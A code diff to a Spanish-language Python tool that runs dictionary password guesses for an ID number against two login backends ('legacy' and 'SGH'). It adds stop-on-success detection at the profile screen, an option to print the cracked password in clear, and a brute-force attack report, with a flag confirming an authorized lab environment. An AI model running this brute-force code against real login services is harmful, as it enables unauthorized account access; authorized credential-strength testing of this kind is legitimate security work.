@@ -21,6 +21,7 @@ from comparador_ingreso import (
     cargar_config,
     contexto_ssl,
     escribir_informe_markdown,
+    es_exito_hasta_perfil,
     intentar_legacy,
     intentar_sgh,
     resumir,
@@ -66,6 +67,17 @@ def parsear_args(argv: Iterable[str] | None = None) -> argparse.Namespace:
         help="Obligatorio: confirma entorno autorizado (no producción).",
     )
     parser.add_argument("--silencioso", action="store_true", help="Sin salida línea a línea.")
+    parser.add_argument(
+        "--hasta-perfil",
+        action=argparse.BooleanOptionalAction,
+        default=True,
+        help="Detener al llegar a selección de perfil (clave en el diccionario).",
+    )
+    parser.add_argument(
+        "--mostrar-clave",
+        action="store_true",
+        help="Si hay acierto, imprimir la clave en claro en el JSON (solo laboratorio).",
+    )
     return parser.parse_args(list(argv) if argv is not None else None)
 
 
@@ -84,6 +96,7 @@ def ejecutar_secuencia_sgh(
     silencioso: bool,
     informe: Informe,
     pausa_ms: int,
+    hasta_perfil: bool,
 ) -> None:
     cookies: dict[str, str] = {}
     for indice, clave in enumerate(claves, start=1):
@@ -101,6 +114,13 @@ def ejecutar_secuencia_sgh(
                 silencioso,
             )
             break
+        if hasta_perfil and es_exito_hasta_perfil(resultado.categoria):
+            informe.registrar_acierto(indice, clave)
+            log_linea(
+                f"\n>>> SGH: clave del diccionario aceptada en intento {indice} (pantalla de perfil).\n",
+                silencioso,
+            )
+            break
         if pausa_ms > 0 and indice < len(claves):
             time.sleep(pausa_ms / 1000.0)
 
@@ -115,21 +135,37 @@ def ejecutar_secuencia_legacy(
     silencioso: bool,
     informe: Informe,
     paralelo: int,
+    hasta_perfil: bool,
 ) -> None:
     if paralelo <= 1:
 
-        def un_intento(emparejado: tuple[int, str]) -> None:
+        def un_intento(emparejado: tuple[int, str]) -> bool:
             indice, clave = emparejado
             resultado = intentar_legacy(config, rut, clave, indice, timeout, ctx)
             resultado.instante = time.perf_counter() - inicio
             informe.agregar(resultado)
             log_linea(
-                f"[LEG {indice:03d}] {resultado.milisegundos:6.0f} ms  {resultado.categoria:24s}  {resultado.detalle[:80]}",
+                f"[LEG {indice:03d}] {resultado.milisegundos:6.0f} ms  {resultado.categoria:24s}  {resultado.detalle[:120]}",
                 silencioso,
             )
+            if resultado.categoria == "error_config":
+                log_linea(
+                    "\nLegacy: revise legacy.baseUrl (API .NET con POST, no SPA IIS / 405).\n",
+                    silencioso,
+                )
+                return False
+            if hasta_perfil and es_exito_hasta_perfil(resultado.categoria):
+                informe.registrar_acierto(indice, clave)
+                log_linea(
+                    f"\n>>> Legacy: clave del diccionario aceptada en intento {indice} (preauthenticate / perfiles).\n",
+                    silencioso,
+                )
+                return False
+            return True
 
         for item in enumerate(claves, start=1):
-            un_intento(item)
+            if not un_intento(item):
+                break
         return
 
     def tarea(emparejado: tuple[int, str]):
@@ -175,6 +211,11 @@ def main(argv: Iterable[str] | None = None) -> int:
         args.silencioso,
     )
 
+    paralelo = args.paralelo_legacy
+    if args.hasta_perfil and paralelo > 1:
+        log_linea("Nota: --hasta-perfil fuerza legacy secuencial (paralelo=1).", args.silencioso)
+        paralelo = 1
+
     if args.objetivo in ("legacy", "ambos"):
         ejecutar_secuencia_legacy(
             config["legacy"],
@@ -185,7 +226,8 @@ def main(argv: Iterable[str] | None = None) -> int:
             inicio,
             args.silencioso,
             informe,
-            args.paralelo_legacy if args.objetivo == "legacy" else 1,
+            paralelo if args.objetivo == "legacy" else 1,
+            args.hasta_perfil,
         )
 
     if args.objetivo in ("sgh", "ambos"):
@@ -201,9 +243,10 @@ def main(argv: Iterable[str] | None = None) -> int:
             args.silencioso,
             informe,
             args.pausa_ms,
+            args.hasta_perfil,
         )
 
-    resumen = resumir(informe)
+    resumen = resumir(informe, incluir_clave_plana=args.mostrar_clave)
     print(json.dumps(resumen, indent=2, ensure_ascii=False))
 
     informe_path = args.informe or Path("informe-ataque-fuerza-bruta.md")
